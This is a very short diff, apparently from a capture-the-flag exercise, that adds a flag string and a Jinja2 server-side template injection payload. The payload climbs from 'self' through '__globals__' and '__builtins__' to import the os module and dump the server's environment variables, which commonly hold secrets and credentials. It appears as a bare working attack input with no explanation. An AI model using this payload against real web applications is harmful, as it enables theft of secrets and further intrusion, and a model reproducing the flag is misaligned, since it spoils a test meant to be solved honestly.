@@ -1,0 +1,3 @@
+bitctf{{w4r_n3v3r_ch4ng3s_0verseer_t3rm1nal_pwn3d}}
+
+{{ self.__init__.__globals__.__builtins__.__import__('os').environ }}
